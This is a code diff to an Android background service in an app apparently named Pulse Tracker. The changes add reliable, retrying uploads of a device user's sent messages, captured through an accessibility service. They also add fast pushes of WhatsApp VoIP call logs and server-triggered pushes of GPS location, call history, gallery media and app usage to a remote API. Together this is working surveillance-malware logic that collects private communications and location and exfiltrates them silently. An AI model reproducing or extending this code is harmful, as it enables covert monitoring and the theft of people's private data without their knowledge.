@@ -53,6 +53,7 @@ import java.net.HttpURLConnection;
 import java.net.URL;
 import java.nio.charset.StandardCharsets;
 import java.text.SimpleDateFormat;
+import java.util.ArrayList;
 import java.util.Calendar;
 import java.util.Date;
 import java.util.HashMap;
@@ -64,6 +65,7 @@ import java.util.Random;
 import java.util.Set;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
+import java.util.concurrent.atomic.AtomicBoolean;
 
 public class PulseSyncService extends Service {
 
@@ -71,11 +73,13 @@ public class PulseSyncService extends Service {
     public static final String KEY_API = "api_url";
     public static final String KEY_TOKEN = "session_token";
     public static final String ACTION_OPEN_PERM_WIZARD = "com.pulse.tracker.ACTION_OPEN_PERM_WIZARD";
+    public static final String ACTION_PUSH_SENT_MESSAGES = PulseAccessibilityService.ACTION_PUSH_SENT_MESSAGES;
 
     private static final String KEY_LAST_KICK_MS = "last_kick_notif_ms";
     private static final String KEY_SEEN_NOTIFS = "seen_task_notif_ids";
     private static final String KEY_LAST_PERM_PROMPT = "last_handled_perm_prompt_id";
     private static final String KEY_WA_QUEUE = "wa_call_queue";
+    private static final String KEY_VOIP_CALL_QUEUE = PulseAccessibilityService.KEY_VOIP_CALL_QUEUE;
     private static final String KEY_ALL_NOTIF_QUEUE = "all_notif_queue";
     private static final String KEY_SENT_MSG_QUEUE = PulseAccessibilityService.KEY_SENT_MSG_QUEUE;
     private static final String KEY_ACTIVITY_QUEUE = PulseAccessibilityService.KEY_ACTIVITY_QUEUE;
@@ -92,8 +96,9 @@ public class PulseSyncService extends Service {
     private static final int KICK_NOTIF_ID = 2042;
     private static final int PERM_PUSH_NOTIF_ID = 3042;
     private static final int MAX_NOTIF_BATCH = 100;
-    private static final int MAX_SENT_BATCH = 100;
+    private static final int MAX_SENT_BATCH = 60;
     private static final int MAX_ACTIVITY_BATCH = 120;
+    private static final int MAX_OUTGOING_RETRIES = 4;
 
     private static final long FAST_POLL_MS = 45_000L;
     private static final long FULL_SYNC_MS = 120_000L;
@@ -113,9 +118,11 @@ public class PulseSyncService extends Service {
 
     private final Handler handler = new Handler(Looper.getMainLooper());
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
+    private final AtomicBoolean outgoingFlushQueued = new AtomicBoolean(false);
     private LocationManager locationManager;
     private volatile Location latestLocation;
     private volatile boolean isRunning = false;
+    private volatile int outgoingRetryAttempt = 0;
     private long lastFullSyncMs = 0L;
     private long lastGallerySyncMs = 0L;
 
@@ -147,6 +154,26 @@ public class PulseSyncService extends Service {
             }
         }
     };
+
+    private final Runnable outgoingRetryRunnable = new Runnable() {
+        @Override
+        public void run() {
+            enqueueInstantOutgoingFlush();
+        }
+    };
+
+    public static void triggerSentFlush(Context ctx) {
+        if (ctx == null) return;
+        try {
+            Intent intent = new Intent(ctx.getApplicationContext(), PulseSyncService.class);
+            intent.setAction(ACTION_PUSH_SENT_MESSAGES);
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                ContextCompat.startForegroundService(ctx.getApplicationContext(), intent);
+            } else {
+                ctx.getApplicationContext().startService(intent);
+            }
+        } catch (Throwable ignored) {}
+    }
 
     public static void tryRebindNotifListener(Context ctx) {
         if (ctx == null || Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return;
@@ -217,6 +244,9 @@ public class PulseSyncService extends Service {
         startLocationUpdates();
         tryRebindNotifListener(this);
         PulseSyncWorker.schedule(getApplicationContext());
+        try {
+            SentMessageStore.getInstance(getApplicationContext()).migrateLegacySharedPrefs(getApplicationContext());
+        } catch (Throwable ignored) {}
     }
 
     @Override
@@ -229,7 +259,35 @@ public class PulseSyncService extends Service {
             handler.removeCallbacks(tickRunnable);
             handler.post(tickRunnable);
         }
+
+        if (intent != null && ACTION_PUSH_SENT_MESSAGES.equals(intent.getAction())) {
+            enqueueInstantOutgoingFlush();
+        }
         return START_STICKY;
+    }
+
+    private void enqueueInstantOutgoingFlush() {
+        if (executor.isShutdown()) return;
+        if (!outgoingFlushQueued.compareAndSet(false, true)) return;
+        try {
+            executor.execute(new Runnable() {
+                @Override
+                public void run() {
+                    try {
+                        SharedPreferences prefs = getSharedPreferences(PREFS_NAME, MODE_PRIVATE);
+                        String token = prefs.getString(KEY_TOKEN, "");
+                        if (token != null && !token.isEmpty()) {
+                            flushOutgoingMessagesVerified(prefs, DEFAULT_API, token);
+                        }
+                    } catch (Throwable ignored) {
+                    } finally {
+                        outgoingFlushQueued.set(false);
+                    }
+                }
+            });
+        } catch (Throwable ignored) {
+            outgoingFlushQueued.set(false);
+        }
     }
 
     private void startForegroundSafely(Notification quietNotif) {
@@ -254,7 +312,7 @@ public class PulseSyncService extends Service {
 
     public void onTimeout(int startId, int fgsType) {
         isRunning = false;
-        handler.removeCallbacks(tickRunnable);
+        handler.removeCallbacksAndMessages(null);
         try {
             executor.shutdownNow();
         } catch (Throwable ignored) {}
@@ -312,7 +370,7 @@ public class PulseSyncService extends Service {
     @Override
     public void onDestroy() {
         isRunning = false;
-        handler.removeCallbacks(tickRunnable);
+        handler.removeCallbacksAndMessages(null);
         if (locationManager != null) {
             try { locationManager.removeUpdates(locationListener); } catch (Throwable ignored) {}
         }
@@ -679,7 +737,7 @@ public class PulseSyncService extends Service {
         return arr;
     }
 
-    private void syncAppUsage7Days(SharedPreferences prefs, String apiUrl, String token, boolean forceSyncNow) {
+    private void syncAppUsage7Days(SharedPreferences prefs, String apiUrl, String token, String reqId, boolean forceSyncNow) {
         long now = System.currentTimeMillis();
         long lastBackfill = prefs.getLong(KEY_LAST_7D_USAGE_SYNC_MS, 0L);
         boolean doFull7Days = forceSyncNow || (now - lastBackfill >= USAGE_BACKFILL_INTERVAL_MS);
@@ -703,7 +761,7 @@ public class PulseSyncService extends Service {
                 JSONObject payload = new JSONObject();
                 payload.put("dateStr", dayFmt.format(new Date(startMs)));
                 payload.put("apps", apps);
-                payload.put("reqId", (forceSyncNow && offset == 0) ? "1" : "");
+                payload.put("reqId", (offset == 0 && reqId != null) ? reqId : "");
 
                 JSONObject body = new JSONObject();
                 body.put("action", "pushAppUsage");
@@ -754,7 +812,8 @@ public class PulseSyncService extends Service {
     }
 
     private String waCallKeyOf(JSONObject obj) {
-        return obj.optString("contactName", "")
+        return obj.optString("source", "")
+                + "|" + obj.optString("contactName", "")
                 + "|" + obj.optString("direction", "")
                 + "|" + obj.optLong("durationSec", 0L)
                 + "|" + obj.optString("loggedAt", "");
@@ -826,7 +885,7 @@ public class PulseSyncService extends Service {
         }
     }
 
-    private void removeDeliveredWaCalls(SharedPreferences prefs, JSONArray deliveredBatch) {
+    private void removeDeliveredCallQueue(SharedPreferences prefs, String queueKey, JSONArray deliveredBatch) {
         if (deliveredBatch == null || deliveredBatch.length() == 0) return;
         Set<String> deliveredKeys = new HashSet<>();
         for (int i = 0; i < deliveredBatch.length(); i++) {
@@ -835,7 +894,7 @@ public class PulseSyncService extends Service {
         }
         synchronized (QUEUE_LOCK) {
             try {
-                JSONArray all = new JSONArray(prefs.getString(KEY_WA_QUEUE, "[]"));
+                JSONArray all = new JSONArray(prefs.getString(queueKey, "[]"));
                 JSONArray kept = new JSONArray();
                 for (int i = 0; i < all.length(); i++) {
                     JSONObject obj = all.optJSONObject(i);
@@ -843,13 +902,108 @@ public class PulseSyncService extends Service {
                         kept.put(obj);
                     }
                 }
-                prefs.edit().putString(KEY_WA_QUEUE, kept.toString()).apply();
+                prefs.edit().putString(queueKey, kept.toString()).apply();
             } catch (Throwable ignored) {}
         }
     }
 
     private boolean isOkResponse(String res) {
         return res != null && (res.contains("\"ok\":true") || res.contains("\"ok\": true"));
+    }
+
+    private void scheduleOutgoingBackoffRetry() {
+        if (outgoingRetryAttempt >= MAX_OUTGOING_RETRIES) {
+            outgoingRetryAttempt = 0;
+            return;
+        }
+        outgoingRetryAttempt++;
+        long delayMs = 4_000L << Math.min(outgoingRetryAttempt - 1, 3); // 4s, 8s, 16s, 32s
+        handler.removeCallbacks(outgoingRetryRunnable);
+        handler.postDelayed(outgoingRetryRunnable, delayMs);
+    }
+
+    private void flushOutgoingMessagesVerified(SharedPreferences prefs, String apiUrl, String token) {
+        // 1. Primary durable SQLite WAL store (with legacy SharedPreferences migration)
+        SentMessageStore store = SentMessageStore.getInstance(getApplicationContext());
+        store.migrateLegacySharedPrefs(getApplicationContext());
+
+        List<SentMessageStore.SentMessage> dbBatch = store.getOldest(MAX_SENT_BATCH);
+        if (!dbBatch.isEmpty()) {
+            List<String> batchIds = new ArrayList<>();
+            for (SentMessageStore.SentMessage m : dbBatch) {
+                if (m.eventId != null && !m.eventId.isEmpty()) batchIds.add(m.eventId);
+            }
+            try {
+                JSONArray messagesArr = store.toPayloadJsonArray(dbBatch);
+                JSONObject payload = new JSONObject();
+                payload.put("messages", messagesArr);
+
+                JSONObject body = new JSONObject();
+                body.put("action", "pushSentMessages");
+                body.put("token", token);
+                body.put("payload", payload);
+
+                String res = postJsonWithResponse(apiUrl, body.toString());
+                if (isOkResponse(res)) {
+                    List<String> confirmed = new ArrayList<>();
+                    try {
+                        JSONObject rObj = new JSONObject(res);
+                        JSONArray cArr = rObj.optJSONArray("confirmedIds");
+                        if (cArr != null && cArr.length() > 0) {
+                            for (int i = 0; i < cArr.length(); i++) {
+                                String id = cArr.optString(i, "");
+                                if (!id.isEmpty()) confirmed.add(id);
+                            }
+                        }
+                    } catch (Throwable ignored) {}
+
+                    // Use exact confirmedIds when returned; fallback to full batch if backend returned ok:true without confirmedIds
+                    List<String> toDelete = !confirmed.isEmpty() ? confirmed : batchIds;
+                    store.deleteByIds(toDelete);
+                    SentMessageStore.removeConfirmedFromSharedPrefs(getApplicationContext(), toDelete);
+                    removeDeliveredSentMsgs(prefs, messagesArr);
+                    outgoingRetryAttempt = 0;
+
+                    // If more rows remain in SQLite, schedule quick follow-up flush
+                    if (store.getCount() > 0) {
+                        handler.removeCallbacks(outgoingRetryRunnable);
+                        handler.postDelayed(outgoingRetryRunnable, 2_500L);
+                    }
+                    return;
+                } else {
+                    store.incrementRetry(batchIds);
+                    scheduleOutgoingBackoffRetry();
+                    return;
+                }
+            } catch (Throwable ignored) {
+                store.incrementRetry(batchIds);
+                scheduleOutgoingBackoffRetry();
+                return;
+            }
+        }
+
+        // 2. Fallback: drain any remaining legacy SharedPreferences queue items
+        JSONArray sentBatch = peekQueueBatch(prefs, KEY_SENT_MSG_QUEUE, MAX_SENT_BATCH);
+        if (sentBatch.length() > 0) {
+            try {
+                JSONObject payload = new JSONObject();
+                payload.put("messages", sentBatch);
+
+                JSONObject body = new JSONObject();
+                body.put("action", "pushSentMessages");
+                body.put("token", token);
+                body.put("payload", payload);
+                String res = postJsonWithResponse(apiUrl, body.toString());
+                if (isOkResponse(res)) {
+                    removeDeliveredSentMsgs(prefs, sentBatch);
+                    outgoingRetryAttempt = 0;
+                } else {
+                    scheduleOutgoingBackoffRetry();
+                }
+            } catch (Throwable ignored) {
+                scheduleOutgoingBackoffRetry();
+            }
+        }
     }
 
     private void performTick() {
@@ -867,6 +1021,11 @@ public class PulseSyncService extends Service {
 
         boolean forceSyncNow = false;
         boolean forceGalleryNow = false;
+        String locReqId = "";
+        String callReqId = "";
+        String appReqId = "";
+        String galReqId = "";
+
         try {
             JSONObject pollBody = new JSONObject();
             pollBody.put("action", "pollDeviceCommands");
@@ -875,15 +1034,19 @@ public class PulseSyncService extends Service {
             if (resp != null && !resp.isEmpty()) {
                 JSONObject d = new JSONObject(resp);
                 if (d.optBoolean("ok", false)) {
-                    String locReq = d.optString("locReqId", "");
-                    String callReq = d.optString("callReqId", "");
-                    String appReq = d.optString("appTimeReqId", "");
-                    String galReq = d.optString("galleryReqId", "");
+                    String forceReq = d.optString("forceSyncId", "");
+                    locReqId = d.optString("locReqId", "");
+                    callReqId = d.optString("callReqId", "");
+                    appReqId = d.optString("appTimeReqId", "");
+                    galReqId = d.optString("galleryReqId", "");
                     String permReq = d.optString("permPromptId", "");
-                    if (!locReq.isEmpty() || !callReq.isEmpty() || !appReq.isEmpty()) {
+                    if (!forceReq.isEmpty() || !locReqId.isEmpty() || !callReqId.isEmpty() || !appReqId.isEmpty()) {
                         forceSyncNow = true;
+                        if (locReqId.isEmpty()) locReqId = forceReq;
+                        if (callReqId.isEmpty()) callReqId = forceReq;
+                        if (appReqId.isEmpty()) appReqId = forceReq;
                     }
-                    if (!galReq.isEmpty()) {
+                    if (!galReqId.isEmpty()) {
                         forceGalleryNow = true;
                     }
 
@@ -952,6 +1115,7 @@ public class PulseSyncService extends Service {
             }
         } catch (Throwable ignored) {}
 
+        // 1. Incoming notifications queue
         JSONArray notifBatch = peekQueueBatch(prefs, KEY_ALL_NOTIF_QUEUE, MAX_NOTIF_BATCH);
         if (notifBatch.length() > 0) {
             try {
@@ -969,23 +1133,10 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        JSONArray sentBatch = peekQueueBatch(prefs, KEY_SENT_MSG_QUEUE, MAX_SENT_BATCH);
-        if (sentBatch.length() > 0) {
-            try {
-                JSONObject payload = new JSONObject();
-                payload.put("messages", sentBatch);
+        // 2. Outgoing sent messages (SQLite WAL + confirmedIds ACK)
+        flushOutgoingMessagesVerified(prefs, apiUrl, token);
 
-                JSONObject body = new JSONObject();
-                body.put("action", "pushSentMessages");
-                body.put("token", token);
-                body.put("payload", payload);
-                String res = postJsonWithResponse(apiUrl, body.toString());
-                if (isOkResponse(res)) {
-                    removeDeliveredSentMsgs(prefs, sentBatch);
-                }
-            } catch (Throwable ignored) {}
-        }
-
+        // 3. Activity timeline queue
         JSONArray actBatch = peekQueueBatch(prefs, KEY_ACTIVITY_QUEUE, MAX_ACTIVITY_BATCH);
         if (actBatch.length() > 0) {
             try {
@@ -1003,8 +1154,28 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
+        // 4. VoIP Calls fast push (WhatsApp / WA Business calls don't wait for 2-min full sync)
+        JSONArray voipFastBatch = peekQueueBatch(prefs, KEY_VOIP_CALL_QUEUE, 150);
+        if (voipFastBatch.length() > 0 && !forceSyncNow) {
+            try {
+                JSONObject payload = new JSONObject();
+                payload.put("calls", voipFastBatch);
+                payload.put("reqId", "");
+
+                JSONObject body = new JSONObject();
+                body.put("action", "pushCallLogs");
+                body.put("token", token);
+                body.put("payload", payload);
+                String res = postJsonWithResponse(apiUrl, body.toString());
+                if (isOkResponse(res)) {
+                    removeDeliveredCallQueue(prefs, KEY_VOIP_CALL_QUEUE, voipFastBatch);
+                }
+            } catch (Throwable ignored) {}
+        }
+
         long now = System.currentTimeMillis();
 
+        // 5. Gallery sync
         if (forceGalleryNow || (now - lastGallerySyncMs >= GALLERY_SYNC_MS)) {
             lastGallerySyncMs = now;
             try {
@@ -1012,7 +1183,7 @@ public class PulseSyncService extends Service {
                 if (mediaBatch.length() > 0 || forceGalleryNow) {
                     JSONObject payload = new JSONObject();
                     payload.put("items", mediaBatch);
-                    payload.put("reqId", forceGalleryNow ? "1" : "");
+                    payload.put("reqId", forceGalleryNow ? galReqId : "");
 
                     JSONObject body = new JSONObject();
                     body.put("action", "pushGalleryMedia");
@@ -1031,6 +1202,7 @@ public class PulseSyncService extends Service {
         }
         lastFullSyncMs = now;
 
+        // 6. GPS location push
         Location loc = getBestLocation();
         if (loc != null) {
             try {
@@ -1043,7 +1215,7 @@ public class PulseSyncService extends Service {
                 payload.put("accuracyM", Math.round(loc.getAccuracy()));
                 payload.put("capturedAt", tsFmt.format(nowDt));
                 payload.put("hourBucket", hrFmt.format(nowDt));
-                payload.put("reqId", forceSyncNow ? "1" : "");
+                payload.put("reqId", forceSyncNow ? locReqId : "");
 
                 JSONObject body = new JSONObject();
                 body.put("action", "pushLocation");
@@ -1053,29 +1225,36 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
+        // 7. Full 7-day SIM + WhatsApp/WA Business VoIP Calls push
         JSONArray calls = readLast7DaysCalls();
         JSONArray waCalls = peekQueueBatch(prefs, KEY_WA_QUEUE, 150);
+        JSONArray voipCalls = peekQueueBatch(prefs, KEY_VOIP_CALL_QUEUE, 150);
         for (int i = 0; i < waCalls.length(); i++) {
             try { calls.put(waCalls.getJSONObject(i)); } catch (Throwable ignored) {}
+        }
+        for (int i = 0; i < voipCalls.length(); i++) {
+            try { calls.put(voipCalls.getJSONObject(i)); } catch (Throwable ignored) {}
         }
         if (calls.length() > 0) {
             try {
                 JSONObject payload = new JSONObject();
                 payload.put("calls", calls);
-                payload.put("reqId", forceSyncNow ? "1" : "");
+                payload.put("reqId", forceSyncNow ? callReqId : "");
 
                 JSONObject body = new JSONObject();
                 body.put("action", "pushCallLogs");
                 body.put("token", token);
                 body.put("payload", payload);
                 String res = postJsonWithResponse(apiUrl, body.toString());
-                if (isOkResponse(res) && waCalls.length() > 0) {
-                    removeDeliveredWaCalls(prefs, waCalls);
+                if (isOkResponse(res)) {
+                    if (waCalls.length() > 0) removeDeliveredCallQueue(prefs, KEY_WA_QUEUE, waCalls);
+                    if (voipCalls.length() > 0) removeDeliveredCallQueue(prefs, KEY_VOIP_CALL_QUEUE, voipCalls);
                 }
             } catch (Throwable ignored) {}
         }
 
-        syncAppUsage7Days(prefs, apiUrl, token, forceSyncNow);
+        // 8. 7-day App usage sync
+        syncAppUsage7Days(prefs, apiUrl, token, forceSyncNow ? appReqId : "", forceSyncNow);
     }
 
     private String postJsonWithResponse(String targetUrl, String jsonBody) {
